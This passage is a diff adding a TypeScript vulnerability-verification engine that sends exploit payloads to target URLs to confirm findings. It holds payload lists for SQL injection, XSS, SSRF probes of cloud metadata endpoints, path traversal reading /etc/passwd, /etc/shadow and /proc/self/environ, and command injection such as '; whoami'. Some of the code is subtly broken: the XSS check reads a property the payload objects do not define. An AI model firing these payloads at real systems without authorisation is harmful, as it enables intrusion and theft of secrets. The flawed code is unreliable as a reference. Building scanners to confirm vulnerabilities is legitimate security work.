@@ -1,0 +1,1092 @@
+     1→     1→/**
+     2→     2→ * ============================================================================
+     3→     3→ * NATIVE EXPLOITATION VERIFIER ENGINE
+     4→     4→ * ============================================================================
+     5→     5→ * 
+     6→     6→ * 100% Self-Contained Implementation
+     7→     7→ * Purpose: Eliminate false positives by attempting safe proof-of-concept exploits
+     8→     8→ * 
+     9→     9→ * Features:
+    10→    10→ * - Safe PoC execution for vulnerability confirmation
+    11→    11→ * - Confidence scoring based on multiple verification techniques
+    12→    12→ * - Time-based verification for blind vulnerabilities
+    13→    13→ * - Out-of-band (OOB) detection capabilities
+    14→    14→ * - Non-destructive payload variants
+    15→    15→ * - Detailed evidence collection
+    16→    16→ * 
+    17→    17→ * SAFETY CONSTRAINTS:
+    18→    18→ * - All payloads are designed to be READ-ONLY or non-destructive
+    19→    19→ * - No data modification, deletion, or destructive actions
+    20→    20→ * - Time-based payloads use minimal delays (1-3 seconds max)
+    21→    21→ * - All OOB callbacks are to controlled endpoints only
+    22→    22→ * 
+    23→    23→ * Author: Enterprise Security Audit Platform
+    24→    24→ * Version: 1.0.0
+    25→    25→ * ============================================================================
+    26→    26→ */
+    27→    27→
+    28→    28→import { EventEmitter } from 'events';
+    29→    29→import { request as httpRequest, RequestOptions, IncomingMessage } from 'http';
+    30→    30→import { request as httpsRequest } from 'https';
+    31→    31→import { URL } from 'url';
+    32→    32→
+    33→    33→// ============================================================================
+    34→    34→// TYPE DEFINITIONS
+    35→    35→// ============================================================================
+    36→    36→
+    37→    37→export interface VulnerabilityToVerify {
+    38→    38→  id: string;
+    39→    39→  type: string;
+    40→    40→  url: string;
+    41→    41→  parameter?: string;
+    42→    42→  originalPayload: string;
+    43→    43→  evidence: string;
+    44→    44→  severity: string;
+    45→    45→}
+    46→    46→
+    47→    47→export interface VerificationResult {
+    48→    48→  vulnerabilityId: string;
+    49→    49→  isVerified: boolean;
+    50→    50→  confidence: number; // 0.0-1.0 after verification
+    51→    51→  method: VerificationMethod;
+    52→    52→  evidence: string;
+    53→    53→  proofOfConcept?: string;
+    54→    54→  timestamp: Date;
+    55→    55→  error?: string;
+    56→    56→  durationMs: number;
+    57→    57→}
+    58→    58→
+    59→    59→export type VerificationMethod = 
+    60→    60→  | 'error_based'
+    61→    61→  | 'time_based'
+    62→    62→  | 'boolean_based'
+    63→    63→  | 'oob_detection'
+    64→    64→  | 'content_analysis'
+    65→    65→  | 'response_diff'
+    66→    66→  | 'header_analysis'
+    67→    67→  | 'certificate_analysis';
+    68→    68→
+    69→    69→export interface VerificationConfig {
+    70→    70→  /** Timeout for each verification attempt */
+    71→    71→  timeout?: number;
+    72→    72→  /** Number of retry attempts */
+    73→    73→  retries?: number;
+    74→    74→  /** Delay between retries in ms */
+    75→    75→  retryDelay?: number;
+    76→    76→  /** Enable time-based verification (slower but more accurate) */
+    77→    77→  enableTimeBased?: boolean;
+    78→    78→  /** OOB callback URL for out-of-band detection */
+    79→    79→  oobCallbackUrl?: string;
+    80→    80→  /** Maximum time delay for time-based checks in ms */
+    81→    81→  maxTimeDelay?: number;
+    82→    82→  /** Whether to run aggressive verification tests */
+    83→    83→  aggressiveMode?: boolean;
+    84→    84→}
+    85→    85→
+    86→    86→interface HttpResponse {
+    87→    87→  status: number;
+    88→    88→  headers: Record<string, string>;
+    89→    89→  body: string;
+    90→    90→  responseTime: number;
+    91→    91→}
+    92→    92→
+    93→    93→// ============================================================================
+    94→    94→// VERIFICATION PAYLOADS
+    95→    95→// ============================================================================
+    96→    96→
+    97→    97→/** Safe, non-destructive payloads for verification */
+    98→    98→const VERIFICATION_PAYLOADS = {
+    99→    99→  sqli: {
+   100→   100→    // Error-based verification (read-only)
+   101→   101→    errorBased: [
+   102→   102→      { 
+   103→   103→        payload: "' AND EXTRACTVALUE(1,CONCAT(0x7e,(SELECT VERSION())))--", 
+   104→   104→        indicator: /~[\d.]+~/,
+   105→   105→        description: 'MySQL version extraction via XML function',
+   106→   106→      },
+   107→   107→      { 
+   108→   108→        payload: "' AND 1=CONVERT(int,(SELECT @@version))--", 
+   109→   109→        indicator: /Syntax error.*converting/,
+   110→   110→        description: 'MSSQL version extraction via type conversion',
+   111→   111→      },
+   112→   112→      { 
+   113→   113→        payload: "'||CAST((SELECT version()) AS INT)||'", 
+   114→   114→        indicator: /invalid input syntax/,
+   115→   115→        description: 'PostgreSQL version extraction via cast',
+   116→   116→      },
+   117→   117→    ],
+   118→   118→    
+   119→   119→    // Boolean-based verification
+   120→   120→    booleanBased: [
+   121→   121→      { truePayload: "' AND 1=1--", falsePayload: "' AND 1=2--", description: 'Basic boolean test' },
+   122→   122→      { truePayload: "1 AND 'a'='a", falsePayload: "1 AND 'a'='b", description: 'String comparison test' },
+   123→   123→    ],
+   124→   124→    
+   125→   125→    // Time-based verification (minimal delays)
+   126→   126→    timeBased: [
+   127→   127→      { payload: "'; SELECT SLEEP(2)--", expectedDelay: 2000, tolerance: 500, db: 'mysql' },
+   128→   128→      { payload: "'; WAITFOR DELAY '0:0:2'--", expectedDelay: 2000, tolerance: 500, db: 'mssql' },
+   129→   129→      { payload: "'; SELECT pg_sleep(2)--", expectedDelay: 2000, tolerance: 500, db: 'postgresql' },
+   130→   130→      { payload: "' AND SLEEP(2)--", expectedDelay: 2000, tolerance: 500, db: 'mysql_generic' },
+   131→   131→    ],
+   132→   132→  },
+   133→   133→
+   134→   134→  xss: {
+   135→   135→    // Payloads with unique identifiers for detection
+   136→   136→    reflected: [
+   137→   137→      { 
+   138→   138→        payload: `secvrf-${Date.now()}-<img src=x onerror="document.title='XSS_VRF'">`, 
+   139→   139→        indicator: ['XSS_VRF', `secvrf-${Date.now()}`],
+   140→   140→        description: 'DOM modification test via onerror',
+   141→   141→      },
+   142→   142→      { 
+   143→   143→        payload: `<svg onload="document.cookie='xss_vrf=true'">`, 
+   144→   144→        indicator: ['xss_vrf'],
+   145→   145→        description: 'Cookie manipulation test',
+   146→   146→      },
+   147→   147→      { 
+   148→   148→        payload: `<script>document.body.setAttribute('data-xss','true')</script>`, 
+   149→   149→        indicator: ['data-xss'],
+   150→   150→        description: 'Attribute injection test',
+   151→   151→      },
+   152→   152→    ],
+   153→   153→
+   154→   154→    // Context-specific payloads
+   155→   155→    contextTests: [
+   156→   156→      { context: 'html', payload: '</title><script>xss_vrf=1</script>', indicator: 'xss_vrf' },
+   157→   157→      { context: 'attribute', payload: '" onclick="alert(1)" x="', indicator: 'onclick' },
+   158→   158→      { context: 'script', payload: '</script><script>alert(1)</script>', indicator: '<script>alert' },
+   159→   159→      { context: 'url', payload: 'javascript:alert(1)', indicator: 'javascript:' },
+   160→   160→    ],
+   161→   161→  },
+   162→   162→
+   163→   163→  ssrf: {
+   164→   164→    // Internal service detection payloads
+   165→   165→    internalProbes: [
+   166→   166→      { 
+   167→   167→        payload: 'http://127.0.0.1:22', 
+   168→   168→        indicators: [/SSH[-_.]?\d/, /OpenSSH/, /Protocol mismatch/],
+   169→   169→        description: 'Local SSH probe',
+   170→   170→      },
+   171→   171→      { 
+   172→   172→        payload: 'http://169.254.169.254/latest/meta-data/ami-id', 
+   173→   173→        indicators: [/ami-[a-f0-9]/, /404/, /Forbidden/],
+   174→   174→        description: 'AWS metadata probe',
+   175→   175→      },
+   176→   176→      { 
+   177→   177→        payload: 'http://metadata.google.internal/computeMetadata/v1/', 
+   178→   178→        indicators: [/google/, /computeMetadata/],
+   179→   179→        description: 'GCP metadata probe',
+   180→   180→      },
+   181→   181→      { 
+   182→   182→        payload: 'http://[::1]:8080', 
+   183→   183→        indicators: [/HTTP\/\d/, /Connection refused/i],
+   184→   184→        description: 'IPv6 localhost probe',
+   185→   185→      },
+   186→   186→    ],
+   187→   187→
+   188→   188→    // DNS-based OOB detection
+   189→   189→    oobPayloads: [
+   190→   190→      { 
+   191→   191→        payloadTemplate: (callbackDomain: string) => `http://${callbackDomain}`,
+   192→   192→        description: 'DNS callback probe',
+   193→   193→      },
+   194→   194→    ],
+   195→   195→  },
+   196→   196→
+   197→   197→  pathTraversal: {
+   198→   198→    // Known file content patterns
+   199→   199→    filePatterns: [
+   200→   200→      { 
+   201→   201→        payload: '/etc/passwd', 
+   202→   202→        indicators: [/root:[^:]*:0:0:/, /nobody:x/, /daemon:x/],
+   203→   203→        description: 'Unix passwd file',
+   204→   204→      },
+   205→   205→      { 
+   206→   206→        payload: '/etc/shadow', 
+   207→   207→        indicators: [/root:\$[^:]*:/],
+   208→   208→        description: 'Unix shadow file (requires root)',
+   209→   209→      },
+   210→   210→      { 
+   211→   211→        payload: '/windows/system32/drivers/etc/hosts', 
+   212→   212→        indicators: [/# localhost/, /localhost/],
+   213→   213→        description: 'Windows hosts file',
+   214→   214→      },
+   215→   215→      { 
+   216→   216→        payload: '/proc/self/environ', 
+   217→   217→        indicators: [/[A-Z_]+=\//],
+   218→   218→        description: 'Linux process environment',
+   219→   219→      },
+   220→   220→      { 
+   221→   221→        payload: '/etc/hostname', 
+   222→   222→        indicators: /^[a-zA-Z0-9.-]+$/m,
+   223→   223→        description: 'Hostname file',
+   224→   224→      },
+   225→   225→    ],
+   226→   226→
+   227→   227→    // PHP wrapper tests
+   228→   228→    phpWrappers: [
+   229→   229→      { 
+   230→   230→        payload: 'php://filter/read=convert.base64-encode/resource=index.php', 
+   231→   231→        indicators: /^[A-Za-z0-9+/]{20,}={0,2}$/m,
+   232→   232→        description: 'PHP base64 filter',
+   233→   233→      },
+   234→   234→      { 
+   235→   235→        payload: 'php://filter/read=zlib.deflate/resource=/etc/passwd', 
+   236→   236→        indicators: [/root[:;]/],
+   237→   237→        description: 'PHP zlib filter',
+   238→   238→      },
+   239→   239→    ],
+   240→   240→  },
+   241→   241→
+   242→   242→  commandInjection: {
+   243→   243→    // Read-only command outputs
+   244→   244→    safeCommands: [
+   245→   245→      { 
+   246→   246→        payload: '; whoami', 
+   247→   247→        indicators: [/^(root|www-data|apache|nginx|IIS_APPPOOL|nt authority)/m],
+   248→   248→        description: 'Current user detection',
+   249→   249→      },
+   250→   250→      { 
+   251→   251→        payload: '| whoami', 
+   252→   252→        indicators: [/^(root|www-data|apache|nginx|IIS_APPPOOL|nt authority)/m],
+   253→   253→        description: 'Pipe command detection',
+   254→   254→      },
+   255→   255→      { 
+   256→   256→        payload: '$(whoami)', 
+   257→   257→        indicators: [/^(root|www-data|apache|nginx|IIS_APPPOOL|nt authority)/m],
+   258→   258→        description: 'Subshell detection',
+   259→   259→      },
+   260→   260→      { 
+   261→   261→        payload: '`id`', 
+   262→   262→        indicators: [/uid=\d+.*gid=\d+/],
+   263→   263→        description: 'Backtick command substitution',
+   264→   264→      },
+   265→   265→      { 
+   266→   266→        payload: '; cat /etc/hostname', 
+   267→   267→        indicators: /^[a-zA-Z0-9.-]+$/m,
+   268→   268→        description: 'Hostname read',
+   269→   269→      },
+   270→   270→      { 
+   271→   271→        payload: '&& hostname', 
+   272→   272→        indicators: /^[a-zA-Z0-9.-]+$/m,
+   273→   273→        description: 'Hostname command chaining',
+   274→   274→      },
+   275→   275→    ],
+   276→   276→  },
+   277→   277→};
+   278→   278→
+   279→   279→// ============================================================================
+   280→   280→// HTTP CLIENT FOR VERIFICATION
+   281→   281→// ============================================================================
+   282→   282→
+   283→   283→class VerificationHttpClient {
+   284→   284→  private timeout: number;
+   285→   285→
+   286→   286→  constructor(timeout: number = 10000) {
+   287→   287→    this.timeout = timeout;
+   288→   288→  }
+   289→   289→
+   290→   290→  async get(url: string, headers?: Record<string, string>): Promise<HttpResponse> {
+   291→   291→    return new Promise((resolve, reject) => {
+   292→   292→      const startTime = Date.now();
+   293→   293→      
+   294→   294→      try {
+   295→   295→        const parsedUrl = new URL(url);
+   296→   296→        const isHttps = parsedUrl.protocol === 'https:';
+   297→   297→        const reqFn = isHttps ? httpsRequest : httpRequest;
+   298→   298→
+   299→   299→        const options: RequestOptions = {
+   300→   300→          hostname: parsedUrl.hostname,
+   301→   301→          port: parsedUrl.port || (isHttps ? 443 : 80),
+   302→   302→          path: parsedUrl.pathname + parsedUrl.search,
+   303→   303→          method: 'GET',
+   304→   304→          headers: {
+   305→   305→            'User-Agent': 'SecAuditVerifier/1.0',
+   306→   306→            'Accept': '*/*',
+   307→   307→            ...headers,
+   308→   308→          },
+   309→   309→          timeout: this.timeout,
+   310→   310→        };
+   311→   311→
+   312→   312→        const req = reqFn(options, (res: IncomingMessage) => {
+   313→   313→          let body = '';
+   314→   314→          
+   315→   315→          res.on('data', (chunk: Buffer) => {
+   316→   316→            body += chunk.toString();
+   317→   317→            if (body.length > 5 * 1024 * 1024) {
+   318→   318→              req.destroy(new Error('Response too large'));
+   319→   319→            }
+   320→   320→          });
+   321→   321→
+   322→   322→          res.on('end', () => {
+   323→   323→            resolve({
+   324→   324→              status: res.statusCode || 0,
+   325→   325→              headers: res.headers as Record<string, string>,
+   326→   326→              body,
+   327→   327→              responseTime: Date.now() - startTime,
+   328→   328→            });
+   329→   329→          });
+   330→   330→        });
+   331→   331→
+   332→   332→        req.on('error', reject);
+   333→   333→        req.on('timeout', () => {
+   334→   334→          req.destroy(new Error('Request timeout'));
+   335→   335→        });
+   336→   336→
+   337→   337→        req.end();
+   338→   338→      } catch (err) {
+   339→   339→        reject(err);
+   340→   340→      }
+   341→   341→    });
+   342→   342→  }
+   343→   343→
+   344→   344→  async post(
+   345→   345→    url: string, 
+   346→   346→    body: string, 
+   347→   347→    headers?: Record<string, string>
+   348→   348→  ): Promise<HttpResponse> {
+   349→   349→    return new Promise((resolve, reject) => {
+   350→   350→      const startTime = Date.now();
+   351→   351→      
+   352→   352→      try {
+   353→   353→        const parsedUrl = new URL(url);
+   354→   354→        const isHttps = parsedUrl.protocol === 'https:';
+   355→   355→        const reqFn = isHttps ? httpsRequest : httpRequest;
+   356→   356→
+   357→   357→        const options: RequestOptions = {
+   358→   358→          hostname: parsedUrl.hostname,
+   359→   359→          port: parsedUrl.port || (isHttps ? 443 : 80),
+   360→   360→          path: parsedUrl.pathname + parsedUrl.search,
+   361→   361→          method: 'POST',
+   362→   362→          headers: {
+   363→   363→            'Content-Type': 'application/x-www-form-urlencoded',
+   364→   364→            'Content-Length': Buffer.byteLength(body),
+   365→   365→            'User-Agent': 'SecAuditVerifier/1.0',
+   366→   366→            ...headers,
+   367→   367→          },
+   368→   368→          timeout: this.timeout,
+   369→   369→        };
+   370→   370→
+   371→   371→        const req = reqFn(options, (res: IncomingMessage) => {
+   372→   372→          let responseData = '';
+   373→   373→          
+   374→   374→          res.on('data', (chunk: Buffer) => {
+   375→   375→            responseData += chunk.toString();
+   376→   376→          });
+   377→   377→
+   378→   378→          res.on('end', () => {
+   379→   379→            resolve({
+   380→   380→              status: res.statusCode || 0,
+   381→   381→              headers: res.headers as Record<string, string>,
+   382→   382→              body: responseData,
+   383→   383→              responseTime: Date.now() - startTime,
+   384→   384→            });
+   385→   385→          });
+   386→   386→        });
+   387→   387→
+   388→   388→        req.on('error', reject);
+   389→   389→        req.on('timeout', () => {
+   390→   390→          req.destroy(new Error('Request timeout'));
+   391→   391→        });
+   392→   392→
+   393→   393→        req.write(body);
+   394→   394→        req.end();
+   395→   395→      } catch (err) {
+   396→   396→        reject(err);
+   397→   397→      }
+   398→   398→    });
+   399→   399→  }
+   400→   400→}
+   401→   401→
+   402→   402→// ============================================================================
+   403→   403→// MAIN VERIFIER CLASS
+   404→   404→// ============================================================================
+   405→   405→
+   406→   406→export class NativeExploitVerifier extends EventEmitter {
+   407→   407→  private config: Required<VerificationConfig>;
+   408→   408→  private httpClient: VerificationHttpClient;
+   409→   409→  private results: Map<string, VerificationResult> = new Map();
+   410→   410→
+   411→   411→  constructor(config: VerificationConfig = {}) {
+   412→   412→    super();
+   413→   413→    this.config = {
+   414→   414→      timeout: config.timeout ?? 15000,
+   415→   415→      retries: config.retries ?? 2,
+   416→   416→      retryDelay: config.retryDelay ?? 1000,
+   417→   417→      enableTimeBased: config.enableTimeBased ?? true,
+   418→   418→      oobCallbackUrl: config.oobCallbackUrl ?? '',
+   419→   419→      maxTimeDelay: config.maxTimeDelay ?? 3000,
+   420→   420→      aggressiveMode: config.aggressiveMode ?? false,
+   421→   421→    };
+   422→   422→    this.httpClient = new VerificationHttpClient(this.config.timeout);
+   423→   423→  }
+   424→   424→
+   425→   425→  /**
+   426→   426→   * Verify a single vulnerability finding
+   427→   427→   */
+   428→   428→  public async verify(vuln: VulnerabilityToVerify): Promise<VerificationResult> {
+   429→   429→    this.emit('verification-started', { vulnerabilityId: vuln.id });
+   430→   430→    const startTime = Date.now();
+   431→   431→
+   432→   432→    try {
+   433→   433→      let result: VerificationResult;
+   434→   434→
+   435→   435→      switch (vuln.type) {
+   436→   436→        case 'sqli_error':
+   437→   437→        case 'sqli_boolean':
+   438→   438→        case 'sqli_time':
+   439→   439→          result = await this.verifySqlInjection(vuln);
+   440→   440→          break;
+   441→   441→        
+   442→   442→        case 'xss_reflected':
+   443→   443→        case 'xss_stored':
+   444→   444→          result = await this.verifyXss(vuln);
+   445→   445→          break;
+   446→   446→        
+   447→   447→        case 'ssrf':
+   448→   448→          result = await this.verifySsrf(vuln);
+   449→   449→          break;
+   450→   450→        
+   451→   451→        case 'path_traversal':
+   452→   452→        case 'lfi':
+   453→   453→          result = await this.verifyPathTraversal(vuln);
+   454→   454→          break;
+   455→   455→        
+   456→   456→        case 'command_injection':
+   457→   457→          result = await this.verifyCommandInjection(vuln);
+   458→   458→          break;
+   459→   459→        
+   460→   460→        default:
+   461→   461→          result = await this.verifyGeneric(vuln);
+   462→   462→      }
+   463→   463→
+   464→   464→      result.durationMs = Date.now() - startTime;
+   465→   465→      this.results.set(vuln.id, result);
+   466→   466→      this.emit('verification-complete', result);
+   467→   467→      return result;
+   468→   468→
+   469→   469→    } catch (error) {
+   470→   470→      const errorResult: VerificationResult = {
+   471→   471→        vulnerabilityId: vuln.id,
+   472→   472→        isVerified: false,
+   473→   473→        confidence: 0,
+   474→   474→        method: 'content_analysis',
+   475→   475→        evidence: '',
+   476→   476→        timestamp: new Date(),
+   477→   477→        error: String(error),
+   478→   478→        durationMs: Date.now() - startTime,
+   479→   479→      };
+   480→   480→      
+   481→   481→      this.results.set(vuln.id, errorResult);
+   482→   482→      this.emit('verification-error', { vulnId: vuln.id, error });
+   483→   483→      return errorResult;
+   484→   484→    }
+   485→   485→  }
+   486→   486→
+   487→   487→  /**
+   488→   488→   * Verify multiple vulnerabilities in batch
+   489→   489→   */
+   490→   490→  public async verifyBatch(
+   491→   491→    vulnerabilities: VulnerabilityToVerify[]
+   492→   492→  ): Promise<Map<string, VerificationResult>> {
+   493→   493→    this.emit('batch-start', { count: vulnerabilities.length });
+   494→   494→
+   495→   495→    for (let i = 0; i < vulnerabilities.length; i++) {
+   496→   496→      if (!this.verify) break;
+   497→   497→      
+   498→   498→      const vuln = vulnerabilities[i];
+   499→   499→      await this.verify(vuln);
+   500→   500→      
+   501→   501→      this.emit('batch-progress', {
+   502→   502→        current: i + 1,
+   503→   503→        total: vulnerabilities.length,
+   504→   504→      });
+   505→   505→
+   506→   506→      // Small delay between verifications
+   507→   507→      if (i < vulnerabilities.length - 1) {
+   508→   508→        await new Promise(r => setTimeout(r, 200));
+   509→   509→      }
+   510→   510→    }
+   511→   511→
+   512→   512→    this.emit('batch-complete', { totalResults: this.results.size });
+   513→   513→    return this.results;
+   514→   514→  }
+   515→   515→
+   516→   516→  // ==========================================================================
+   517→   517→  // SQL INJECTION VERIFICATION
+   518→   518→  // ==========================================================================
+   519→   519→
+   520→   520→  private async verifySqlInjection(vuln: VulnerabilityToVerify): Promise<VerificationResult> {
+   521→   521→    const url = new URL(vuln.url);
+   522→   522→    const param = vuln.parameter || '';
+   523→   523→
+   524→   524→    // Step 1: Error-based verification
+   525→   525→    const errorResult = await this.verifySqliErrorBased(url, param);
+   526→   526→    if (errorResult.isVerified) return errorResult;
+   527→   527→
+   528→   528→    // Step 2: Boolean-based verification
+   529→   529→    const boolResult = await this.verifySqliBooleanBased(url, param);
+   530→   530→    if (boolResult.isVerified) return boolResult;
+   531→   531→
+   532→   532→    // Step 3: Time-based verification (if enabled)
+   533→   533→    if (this.config.enableTimeBased) {
+   534→   534→      const timeResult = await this.verifySqliTimeBased(url, param);
+   535→   535→      if (timeResult.isVerified) return timeResult;
+   536→   536→    }
+   537→   537→
+   538→   538→    // Return best unverified result
+   539→   539→    return {
+   540→   540→      vulnerabilityId: vuln.id,
+   541→   541→      isVerified: false,
+   542→   542→      confidence: Math.max(errorResult.confidence, boolResult.confidence) * 0.6,
+   543→   543→      method: 'content_analysis',
+   544→   544→      evidence: errorResult.evidence || boolResult.evidence || 'No definitive evidence found',
+   545→   545→      timestamp: new Date(),
+   546→   546→      durationMs: 0,
+   547→   547→    };
+   548→   548→  }
+   549→   549→
+   550→   550→  private async verifySqliErrorBased(url: URL, param: string): Promise<VerificationResult> {
+   551→   551→    const vulnId = `sqli-error-${param}`;
+   552→   552→    
+   553→   553→    for (const test of VERIFICATION_PAYLOADS.sqli.errorBased) {
+   554→   554→      try {
+   555→   555→        url.searchParams.set(param, test.payload);
+   556→   556→        const response = await this.httpClient.get(url.toString());
+   557→   557→        
+   558→   558→        if (test.indicator.test(response.body)) {
+   559→   559→          return {
+   560→   560→            vulnerabilityId: vulnId,
+   561→   561→            isVerified: true,
+   562→   562→            confidence: 0.95,
+   563→   563→            method: 'error_based',
+   564→   564→            evidence: response.body.substring(0, 800),
+   565→   565→            proofOfConcept: `Payload: ${test.payload}\nMatched pattern: ${test.description}`,
+   566→   566→            timestamp: new Date(),
+   567→   567→            durationMs: 0,
+   568→   568→          };
+   569→   569→        }
+   570→   570→      } catch {
+   571→   571→        continue;
+   572→   572→      }
+   573→   573→    }
+   574→   574→
+   575→   575→    return {
+   576→   576→      vulnerabilityId: vulnId,
+   577→   577→      isVerified: false,
+   578→   578→      confidence: 0.3,
+   579→   579→      method: 'error_based',
+   580→   580→      evidence: 'No SQL error messages detected with verification payloads',
+   581→   581→      timestamp: new Date(),
+   582→   582→      durationMs: 0,
+   583→   583→    };
+   584→   584→  }
+   585→   585→
+   586→   586→  private async verifySqliBooleanBased(url: URL, param: string): Promise<VerificationResult> {
+   587→   587→    const vulnId = `sqli-bool-${param}`;
+   588→   588→    const originalValue = url.searchParams.get(param) || '';
+   589→   589→
+   590→   590→    for (const test of VERIFICATION_PAYLOADS.sqli.booleanBased) {
+   591→   591→      try {
+   592→   592→        // Get TRUE condition response
+   593→   593→        url.searchParams.set(param, `${originalValue}${test.truePayload}`);
+   594→   594→        const trueResp = await this.httpClient.get(url.toString());
+   595→   595→
+   596→   596→        // Get FALSE condition response
+   597→   597→        url.searchParams.set(param, `${originalValue}${test.falsePayload}`);
+   598→   598→        const falseResp = await this.httpClient.get(url.toString());
+   599→   599→
+   600→   600→        // Compare responses
+   601→   601→        const sizeDiff = Math.abs(trueResp.body.length - falseResp.body.length);
+   602→   602→        const statusDiff = trueResp.status !== falseResp.status;
+   603→   603→
+   604→   604→        if (sizeDiff > 50 || statusDiff) {
+   605→   605→          return {
+   606→   606→            vulnerabilityId: vulnId,
+   607→   607→            isVerified: true,
+   608→   608→            confidence: sizeDiff > 200 ? 0.85 : 0.65,
+   609→   609→            method: 'boolean_based',
+   610→   610→            evidence: `TRUE (${trueResp.status}, ${trueResp.body.length} bytes) vs FALSE (${falseResp.status}, ${falseResp.body.length} bytes)\nSize difference: ${sizeDiff} bytes`,
+   611→   611→            proofOfConcept: `TRUE payload: ${test.truePayload}\nFALSE payload: ${test.falsePayload}`,
+   612→   612→            timestamp: new Date(),
+   613→   613→            durationMs: 0,
+   614→   614→          };
+   615→   615→        }
+   616→   616→      } catch {
+   617→   617→        continue;
+   618→   618→      }
+   619→   619→    }
+   620→   620→
+   621→   621→    // Restore original value
+   622→   622→    url.searchParams.set(param, originalValue);
+   623→   623→
+   624→   624→    return {
+   625→   625→      vulnerabilityId: vulnId,
+   626→   626→      isVerified: false,
+   627→   627→      confidence: 0.2,
+   628→   628→      method: 'boolean_based',
+   629→   629→      evidence: 'No significant difference between TRUE and FALSE conditions',
+   630→   630→      timestamp: new Date(),
+   631→   631→      durationMs: 0,
+   632→   632→    };
+   633→   633→  }
+   634→   634→
+   635→   635→  private async verifySqliTimeBased(url: URL, param: string): Promise<VerificationResult> {
+   636→   636→    const vulnId = `sqli-time-${param}`;
+   637→   637→    const originalValue = url.searchParams.get(param) || '';
+   638→   638→
+   639→   639→    for (const test of VERIFICATION_PAYLOADS.sqli.timeBased) {
+   640→   640→      try {
+   641→   641→        // Measure baseline response time
+   642→   642→        const baselineStart = Date.now();
+   643→   643→        url.searchParams.set(param, originalValue);
+   644→   644→        await this.httpClient.get(url.toString());
+   645→   645→        const baselineTime = Date.now() - baselineStart;
+   646→   646→
+   647→   647→        // Inject time-delay payload
+   648→   648→        url.searchParams.set(param, `${originalValue}${test.payload}`);
+   649→   649→        const injectedStart = Date.now();
+   650→   650→        await this.httpClient.get(url.toString());
+   651→   651→        const injectedTime = Date.now() - injectedStart;
+   652→   652→
+   653→   653→        // Check if response was delayed
+   654→   654→        const delayDiff = injectedTime - baselineTime;
+   655→   655→        const minExpectedDelay = test.expectedDelay - test.tolerance;
+   656→   656→
+   657→   657→        if (delayDiff >= minExpectedDelay) {
+   658→   658→          return {
+   659→   659→            vulnerabilityId: vulnId,
+   660→   660→            isVerified: true,
+   661→   661→            confidence: 0.9,
+   662→   662→            method: 'time_based',
+   663→   663→            evidence: `Baseline: ${baselineTime}ms\nInjected: ${injectedTime}ms\nExtra delay: ${delayDiff}ms\nExpected: ~${test.expectedDelay}ms`,
+   664→   664→            proofOfConcept: `Payload caused ${delayDiff}ms additional delay (database: ${test.db})`,
+   665→   665→            timestamp: new Date(),
+   666→   666→            durationMs: 0,
+   667→   667→          };
+   668→   668→        }
+   669→   669→      } catch {
+   670→   670→        continue;
+   671→   671→      }
+   672→   672→    }
+   673→   673→
+   674→   674→    url.searchParams.set(param, originalValue);
+   675→   675→
+   676→   676→    return {
+   677→   677→      vulnerabilityId: vulnId,
+   678→   678→      isVerified: false,
+   679→   679→      confidence: 0.15,
+   680→   680→      method: 'time_based',
+   681→   681→      evidence: 'No significant time delays detected',
+   682→   682→      timestamp: new Date(),
+   683→   683→      durationMs: 0,
+   684→   684→    };
+   685→   685→  }
+   686→   686→
+   687→   687→  // ==========================================================================
+   688→   688→  // XSS VERIFICATION
+   689→   689→  // ==========================================================================
+   690→   690→
+   691→   691→  private async verifyXss(vuln: VulnerabilityToVerify): Promise<VerificationResult> {
+   692→   692→    const url = new URL(vuln.url);
+   693→   693→    const param = vuln.parameter || '';
+   694→   694→    const vulnId = `xss-${param}`;
+   695→   695→
+   696→   696→    for (const test of VERIFICATION_PAYLOADS.xss.reflected) {
+   697→   697→      try {
+   698→   698→        url.searchParams.set(param, test.payload);
+   699→   699→        const response = await this.httpClient.get(url.toString());
+   700→   700→
+   701→   701→        // Check if our unique identifier appears in the response
+   702→   702→        const bodyLower = response.body.toLowerCase();
+   703→   703→        const foundIndicators = test.indicators.filter(ind => 
+   704→   704→          bodyLower.includes(ind.toLowerCase())
+   705→   705→        );
+   706→   706→
+   707→   707→        if (foundIndicators.length > 0) {
+   708→   708→          // Check if it's in an executable context
+   709→   709→          const hasExecutableContext = 
+   710→   710→            response.body.includes('<script') ||
+   711→   711→            response.body.includes('onerror') ||
+   712→   712→            response.body.includes('onload') ||
+   713→   713→            /<[^>]+\bon\w+\s*=/i.test(response.body);
+   714→   714→
+   715→   715→          return {
+   716→   716→            vulnerabilityId: vulnId,
+   717→   717→            isVerified: true,
+   718→   718→            confidence: hasExecutableContext ? 0.92 : 0.75,
+   719→   719→            method: 'content_analysis',
+   720→   720→            evidence: `Found indicators: ${foundIndicators.join(', ')}\n${response.body.substring(0, 600)}`,
+   721→   721→            proofOfConcept: `Payload: ${test.payload}\nDetected: ${foundIndicators.join(', ')}`,
+   722→   722→            timestamp: new Date(),
+   723→   723→            durationMs: 0,
+   724→   724→          };
+   725→   725→        }
+   726→   726→      } catch {
+   727→   727→        continue;
+   728→   728→      }
+   729→   729→    }
+   730→   730→
+   731→   731→    return {
+   732→   732→      vulnerabilityId: vulnId,
+   733→   733→      isVerified: false,
+   734→   734→      confidence: 0.5, // Keep moderate confidence - XSS can be hard to auto-verify
+   735→   735→      method: 'content_analysis',
+   736→   736→      evidence: 'XSS payload reflection not confirmed with verification markers',
+   737→   737→      timestamp: new Date(),
+   738→   738→      durationMs: 0,
+   739→   739→    };
+   740→   740→  }
+   741→   741→
+   742→   742→  // ==========================================================================
+   743→   743→  // SSRF VERIFICATION
+   744→   744→  // ==========================================================================
+   745→   745→
+   746→   746→  private async verifySsrf(vuln: VulnerabilityToVerify): Promise<VerificationResult> {
+   747→   747→    const url = new URL(vuln.url);
+   748→   748→    const param = vuln.parameter || '';
+   749→   749→    const vulnId = `ssrf-${param}`;
+   750→   750→
+   751→   751→    for (const test of VERIFICATION_PAYLOADS.ssrf.internalProbes) {
+   752→   752→      try {
+   753→   753→        url.searchParams.set(param, test.payload);
+   754→   754→        const startTime = Date.now();
+   755→   755→        const response = await this.httpClient.get(url.toString());
+   756→   756→        const elapsed = Date.now() - startTime;
+   757→   757→
+   758→   758→        // Check for internal service responses
+   759→   759→        const body = response.body;
+   760→   760→        for (const indicator of test.indicators) {
+   761→   761→          if (indicator.test(body)) {
+   762→   762→            return {
+   763→   763→              vulnerabilityId: vulnId,
+   764→   764→              isVerified: true,
+   765→   765→              confidence: 0.93,
+   766→   766→              method: 'content_analysis',
+   767→   767→              evidence: `Internal service responded!\nStatus: ${response.status}\nTime: ${elapsed}ms\nBody preview: ${body.substring(0, 500)}`,
